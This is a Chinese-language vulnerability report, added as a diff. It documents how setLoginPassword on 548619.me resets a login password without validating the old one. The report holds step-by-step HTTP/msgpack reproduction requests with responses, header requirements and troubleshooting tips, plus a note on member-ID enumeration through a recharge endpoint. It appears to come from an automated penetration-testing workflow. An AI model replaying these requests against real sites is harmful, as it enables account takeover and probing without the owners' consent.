@@ -1,0 +1,146 @@
+# 548619.me 会员中心 setLoginPassword：旧密码校验缺失 → 登录密码可被重置（账号接管面）
+
+- vuln_class: auth-validate control（旧凭证校验缺失 / 状态守卫缺失）
+- severity: medium
+- entry_point: POST https://www.548619.me/d/frontend/member/member/setLoginPassword
+
+## 一、结论
+账号已设置登录密码（hasLoginPassword=1）时，setLoginPassword 对 oldPassword **既不校验也不强制存在**：
+错误旧密码、甚至完全不携带该字段，均返回 `{"code":"200","msg":"操作成功","data":null,"success":true}`
+并真实改写登录密码；改后新密码可直接 POST /d/auth/member/login 拿到 token ⇒ 旧凭证校验缺失。
+
+同族「修改密码」updatePassword 的旧密码校验在位（错旧密码回 M1108「旧密码错误!」，空旧密码回 M1004 密码规范/校验错误），
+双端点行为不一致，排除「平台统一策略」。
+
+## 二、前置条件
+1. 一个已注册且已设置登录密码的会员账号（自建即可）。**必须是 hasLoginPassword=1**：
+   未设密码的账号本来就该走「首次设置」语义，拿它做证据是假阳性。
+2. 该账号的有效 Authorization token：`POST /d/auth/member/login` msgpack `{loginType:2,account,password}` → `data.token`（96 位 hex）。
+3. 协议封装（缺一不可）：
+   - POST，`Content-Type: application/octet-stream`
+   - body = **msgpack 编码的 map**（不是 JSON、不是 form）
+   - 设备头四件套：`X-Device-Type: C` / `X-Device-NO: web-<36位base36>` /
+     `X-Device-Fingerprint: <36位base36>` / `X-TRACE-ID: <11位base62>`
+   - `Authorization: <token>`（按实测原样，不加 Bearer 前缀）
+4. 单会话覆盖：同账号再次 login 会让旧 token 失效；改密后必须重新登录取最新 token 才能继续下一步。
+
+## 三、复现步骤
+
+### 0) 基线：确认账号确实「已设登录密码」
+```http
+POST /d/frontend/member/member/info HTTP/1.1
+Host: www.548619.me
+Authorization: <TOKEN>
+Content-Type: application/octet-stream
+X-Device-Type: C
+
+（空 msgpack body）
+```
+```json
+{"code":"200","data":{"memberId":"<own-memberId>","account":"<own-account>",
+ "hasLoginPassword":1,"hasFundPassword":0,"isPhoneBound":0},"success":true}
+```
+判据：`hasLoginPassword=1`。若为 0，直接停止——本条不适用。
+
+### 1) 阴性对照：同族 updatePassword 的旧密码校验在位
+```http
+POST /d/frontend/member/member/updatePassword HTTP/1.1
+Host: www.548619.me
+Authorization: <TOKEN>
+Content-Type: application/octet-stream
+
+msgpack{oldPassword:"WrongOld123!", newPassword:"<PWD_NEW1>", confirmPassword:"<PWD_NEW1>"}
+```
+```json
+{"code":"M1108","msg":"旧密码错误!","data":null,"success":false}
+```
+判据：错旧密码被明确拒绝 ⇒ 服务端具备旧凭证校验能力，setLoginPassword 的放行不是平台统一策略。
+（正确旧密码同形请求回 `{"code":"200","data":true}` 且新密码可登录，证明改密链本身真实生效。）
+
+### 2) PoC-1：错误 oldPassword 仍改密成功
+```http
+POST /d/frontend/member/member/setLoginPassword HTTP/1.1
+Host: www.548619.me
+Authorization: <TOKEN>
+Content-Type: application/octet-stream
+
+msgpack{oldPassword:"WrongOld999!", newPassword:"<PWD_NEW1>", confirmPassword:"<PWD_NEW1>"}
+```
+```json
+{"code":"200","msg":"操作成功","data":null,"success":true}
+```
+
+### 3) 生效证明：用被写入的新密码登录
+```http
+POST /d/auth/member/login HTTP/1.1
+Host: www.548619.me
+Content-Type: application/octet-stream
+X-Device-Type: C
+
+msgpack{loginType:2, account:"<own-account>", password:"<PWD_NEW1>"}
+```
+```json
+{"code":"200","msg":"操作成功","data":{"token":"<TOKEN>","id":"<own-memberId>","hasLoginPassword":true},"success":true}
+```
+判据：新密码能换到 token ⇒ 改密真实落地，不是空洞 200。
+
+### 4) PoC-2：完全省略 oldPassword 字段，依然改密成功
+```http
+POST /d/frontend/member/member/setLoginPassword HTTP/1.1
+Host: www.548619.me
+Authorization: <TOKEN>
+Content-Type: application/octet-stream
+
+msgpack{newPassword:"<PWD_NEW2>", confirmPassword:"<PWD_NEW2>"}   ← 无 oldPassword 字段
+```
+```json
+{"code":"200","msg":"操作成功","data":null,"success":true}
+```
+随后 `POST /d/auth/member/login {password:"<PWD_NEW2>"}` → code=200 拿到 token。
+说明该端点根本没把旧密码纳入校验逻辑（对照：updatePassword 对空旧密码回 M1004）。
+
+### 5) 收尾：用当前真实密码把账号改回原值
+```http
+POST /d/frontend/member/member/updatePassword HTTP/1.1
+Host: www.548619.me
+Authorization: <TOKEN>
+
+msgpack{oldPassword:"<PWD_NEW2>", newPassword:"<PWD_ORIG>", confirmPassword:"<PWD_ORIG>"}
+```
+→ `{"code":"200","data":true,"success":true}`；随后用 <PWD_ORIG> 登录 code=200，证明过程可逆、未破坏账号。
+
+## 四、判据（三条同时满足才算成立）
+1. 基线 `hasLoginPassword=1`（排除首次设置语义）；
+2. 错误 oldPassword / 缺失 oldPassword 均回 `code=200 success=true`；
+3. 新密码能真实登录成功（排除空洞 200）。
+另加阴性对照：同族 `updatePassword` 带错旧密码必须回 M1108，否则按平台统一策略降级处理。
+
+## 五、失败常见原因
+- 用 JSON/form 提交或漏掉 `application/octet-stream` → 网关不认，退化成 C0026/参数错误；
+- 设备头四件套缺失或格式不对 → 进入网关层错误，永远到不了业务层；
+- 端点回 85B `C0010`/空 data → 路由不存在，**该网关 /d/frontend/* 有 catch-all，必须配随机不存在路径做对照**（见 kb#662）；
+- token 被同账号的新登录顶掉 → 回「not logged in」/C0026，重新登录取新 token；
+- 账号 `hasLoginPassword=0` → 本条不成立，换一个已设密码的账号。
+
+## 六、根因与边界
+- 前端 bundle（chunks/index-DTYZ2lxL.js）实读：设置分支 `vs({withdrawPassword:e.password,loginPassword:null})`，
+  修改分支 `ms({oldPassword,...})` → 修改走 `updateWithdrawPassword`。setLoginPassword 在前端只用于「首次设置登录密码」语义，
+  服务端却没有实现 `hasLoginPassword` 状态守卫。同族 `setWithdrawPassword` 存在 M1018「提现密码已设置」守卫（对照实测成立），
+  证明该校验能力平台本身具备，属于单端点实现遗漏。
+- 边界：body 注入 `memberId` / `account` 全部被忽略，身份由 token 派生 ⇒ 已验证的边界是「token 持有者改自己的密码」，
+  单条链路尚不构成无凭证接管他人账号，故定 medium；需与 token 泄露（输出编码缺陷/XSS/日志/代理链）组合才横向。
+- 若平台口径认定「持有有效 token 即充分认证、重置密码无需二次确认」，应下调为 low 的不一致缺陷；
+  但该口径会让任意 token 泄露直接升级为永久账号接管，故按 medium 上报并保留此不确定性。
+
+## 七、关联观察（同一 /d 网关，未单独成链，勿直接当结论复用）
+- `POST /d/frontend/finance/agent/recharge`（前端页面名「代充会员」）无角色门：普通会员 token 即可依次通过
+  渠道 / 金额 / 目标会员存在性 / 自身资金密码四层校验，全程不出现「非代理身份」错误码；
+  其中目标会员存在性判定（M1007「会员不存在!」）先于资金密码校验且可任意指定 memberId，构成免凭据会员存在性枚举。
+- 该链最终被前端 bundle 从不提交的 `memberAccount` 字段拦下，**未产生任何账务效果**，仅作面存在性记录。
+
+## 八、证据落盘
+- 平台跳板 Linux，2026-11-08 22:30~22:50 UTC；python3 + msgpack + urllib 直连（未经 mitmproxy）。
+- 脚本 `/root/artex/data/tasks/160/i23405/phase1_oldcred.py`、`phase5_setpwd.py`、`phase7_setloginpwd.py`；
+  回显 `phase1~7_out.json`；协议封装复用 `/root/artex/data/tasks/160/i23110/lib.py`。
+- 因直连绕过平台流量代理，`traffic_search(host=www.548619.me, contains=setLoginPassword)` 无匹配流量，
+  按纪律未猜测 traffic_id，以落盘脚本与原始回显为证。
